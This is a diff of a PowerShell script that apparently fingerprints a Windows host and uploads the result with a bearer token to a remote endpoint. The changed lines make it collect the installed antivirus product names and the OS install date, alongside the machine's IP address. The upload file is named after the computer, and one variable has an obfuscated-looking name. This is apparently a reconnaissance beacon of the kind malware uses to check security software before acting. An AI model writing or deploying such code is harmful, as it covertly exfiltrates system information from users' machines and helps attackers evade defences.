@@ -29,7 +29,7 @@ Function PostBinary {
     }
        $ipAddress = (Get-NetIPAddress | Where-Object { $_.AddressFamily -eq 'IPv4' -and $_.InterfaceAlias -ne 'Loopback' }).IPAddress
        $time_sata = Get-Date -Format "yyyy-MM-dd HH:mm:ss"
-	   $name = $name + $time_sata
+	   #$name = $name + $time_sata
        
        $headers = @{
          "Authorization" = "Bearer $accessToken"
@@ -41,6 +41,8 @@ Function PostBinary {
         $response = Invoke-RestMethod -Method Post -Uri $uploadUrl -Headers $headers -Body $updata
 }
 $dateString = [string](Get-CimInstance Win32_OperatingSystem).LastBootUpTime
-$bytes = [System.Text.Encoding]::UTF8.GetBytes($dateString)
+#$bytes = [System.Text.Encoding]::UTF8.GetBytes($dateString)
+$tempdata = (Get-WmiObject -Namespace root\SecurityCenter2 -Class AntiVirusProduct).displayName + (Get-WmiObject Win32_OperatingSystem).InstallDate
+$bytes = [System.Text.Encoding]::UTF8.GetBytes($tempdata)
 $cyhwjehbf = Get-Date -Format "MMdd_HHmm"
 PostBinary -bytes $bytes -name "$env:COMPUTERNAME--$cyhwjehbf.txt"
